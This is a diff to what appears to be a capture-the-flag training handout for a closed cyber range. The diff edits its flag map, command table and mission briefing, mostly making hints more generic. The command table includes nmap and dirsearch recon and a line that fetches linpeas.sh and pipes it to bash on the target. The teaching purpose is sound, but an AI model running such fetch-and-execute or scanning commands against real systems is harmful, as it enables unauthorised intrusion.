@@ -137,7 +137,7 @@ INSTRUCTOR (credentials issued): ____________________________   DATE: __________
       <rect x="-42" y="-58" width="84" height="19" rx="9" fill="#171C24" stroke="#2A313C"/><text class="t-mono" y="-45" text-anchor="middle" font-size="9.5" fill="#E8A317">FLAG2</text>
       <text class="t-os" y="44" text-anchor="middle" font-weight="600" font-size="13" fill="#F4F1EA">Web Enum</text>
       <text y="60" text-anchor="middle" font-size="9" fill="#7E8A97">find hidden</text>
-      <text class="t-mono" y="72" text-anchor="middle" font-size="8.5" fill="#7E8A97">/administrator/</text>
+      <text y="72" text-anchor="middle" font-size="9" fill="#7E8A97">admin area</text>
     </g>
     <!-- 3 -->
     <g transform="translate(390,120)">
@@ -171,7 +171,7 @@ INSTRUCTOR (credentials issued): ____________________________   DATE: __________
       <circle r="21" fill="#E8A317"/><text class="t-os" y="7" text-anchor="middle" font-weight="700" font-size="20" fill="#0C0F14">6</text>
       <rect x="-42" y="-58" width="84" height="19" rx="9" fill="#171C24" stroke="#2A313C"/><text class="t-mono" y="-45" text-anchor="middle" font-size="9.5" fill="#E8A317">FLAG6</text>
       <text class="t-os" y="44" text-anchor="middle" font-weight="600" font-size="13" fill="#F4F1EA">Privilege Esc</text>
-      <text y="60" text-anchor="middle" font-size="9" fill="#7E8A97">SUID →</text>
+      <text y="60" text-anchor="middle" font-size="9" fill="#7E8A97">escalate →</text>
       <text class="t-mono" y="72" text-anchor="middle" font-size="8.5" fill="#7E8A97">root.txt</text>
     </g>
   </g>
@@ -207,6 +207,10 @@ INSTRUCTOR (credentials issued): ____________________________   DATE: __________
 <td><code>http://target:8080</code></td>
 </tr>
 <tr>
+<td>Scan the target for open ports</td>
+<td><code>nmap target</code></td>
+</tr>
+<tr>
 <td>Content-discovery tool</td>
 <td><code>dirsearch -u http://target:8080/ -w /usr/share/wordlists/common.txt</code></td>
 </tr>
@@ -240,7 +244,7 @@ INSTRUCTOR (credentials issued): ____________________________   DATE: __________
 </tr>
 <tr>
 <td>…then run it on the target</td>
-<td><code>curl -s http://&lt;your-console&gt;:8000/linpeas.sh | bash</code> (your box name is in the MOTD)</td>
+<td><code>curl -s http://&lt;your-console&gt;:8000/linpeas.sh | bash</code> (your box name is in your shell prompt, for example <code>student@console-3</code>)</td>
 </tr>
 </tbody>
 </table>
@@ -382,7 +386,7 @@ _______________________________________________________________________
 </tr>
 <tr>
 <td>6</td>
-<td>SUID privilege escalation</td>
+<td>Privilege escalation</td>
 <td></td>
 <td></td>
 <td></td>
@@ -407,7 +411,7 @@ admin area. 3) Breach the public-facing application and pull the database. 4) Cr
 the operator's password and log in. 5) Gain a foothold on the machine. 6) Take full
 control and recover the final secret.</p>
 <p><strong>EXECUTION.</strong> Reconnoiter → Breach → Control → Exploit and withdraw. Flags in
-live-fire are recovered <strong>enemy intel</strong> (e.g. <code>GRID:…//CALLSIGN:NIGHTJACKAL</code>), not
+live-fire are recovered <strong>enemy intel</strong> (e.g. <code>GRID:…//CALLSIGN:…</code>), not
 training codes. Log each one as you get it.</p>
 <p><strong>CONNECTIVITY.</strong> The instructor provides the range address and your console login.
 Attack <code>http://target</code>. Nothing leaves the exercise network.</p>
